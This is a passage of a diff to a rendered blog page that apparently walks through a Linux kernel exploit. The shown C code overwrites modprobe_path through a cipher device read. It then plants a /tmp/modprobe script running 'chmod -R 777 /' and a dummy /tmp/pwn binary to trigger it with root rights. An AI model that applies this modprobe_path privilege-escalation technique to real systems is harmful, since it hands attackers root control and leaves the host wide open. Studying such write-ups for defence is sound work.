+</span></span></span><span class="line"><span class="cl">    <span class="c1">// When we call read() to the cipher_fd_2, the text chunk is now pointed to the modprobe_path (because the priv == chipher_fd-&gt;priv-&gt;text)
+</span></span></span><span class="line"><span class="cl">    <span class="nf">read</span><span class="p">(</span><span class="n">cipher_fd_2</span><span class="p">,</span> <span class="n">buf</span><span class="p">,</span> <span class="mh">0x60</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="p">}</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">puts</span><span class="p">(</span><span class="s">&#34;[+] Finished overwriting modprobe_path&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">puts</span><span class="p">(</span><span class="s">&#34;[+] Press enter to continue...&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">getchar</span><span class="p">();</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// Create the evil script and create unrecognized binary header
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="nf">system</span><span class="p">(</span><span class="s">&#34;echo -e &#39;#!/bin/sh</span><span class="se">\n</span><span class="s">chmod -R 777 /&#39; &gt; /tmp/modprobe&#34;</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">  <span class="nf">system</span><span class="p">(</span><span class="s">&#34;echo -e &#39;#!/bin/sh</span><span class="se">\n</span><span class="s">chmod -R 777 /&#39; &gt; /tmp/modprobe&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">system</span><span class="p">(</span><span class="s">&#34;chmod +x /tmp/modprobe&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">system</span><span class="p">(</span><span class="s">&#34;echo -e &#39;</span><span class="se">\xde\xad\xbe\xef</span><span class="s">&#39; &gt; /tmp/pwn&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">system</span><span class="p">(</span><span class="s">&#34;chmod +x /tmp/pwn&#34;</span><span class="p">);</span>
@@ -1027,7 +1027,7 @@
 </div>
 </article></div>
             </main><footer class="footer">
-        <div class="footer-container"><div class="footer-line" itemscope itemtype="http://schema.org/CreativeWork"><i class="far fa-copyright fa-fw" aria-hidden="true"></i><span itemprop="copyrightYear">2019 - 2025</span><span class="author" itemprop="copyrightHolder">&nbsp;<a href="/" target="_blank"></a></span></div>
+        <div class="footer-container"><div class="footer-line" itemscope itemtype="http://schema.org/CreativeWork"><i class="far fa-copyright fa-fw" aria-hidden="true"></i><span itemprop="copyrightYear">2019 - 2026</span><span class="author" itemprop="copyrightHolder">&nbsp;<a href="/" target="_blank"></a></span></div>
         </div>
     </footer></div>
 
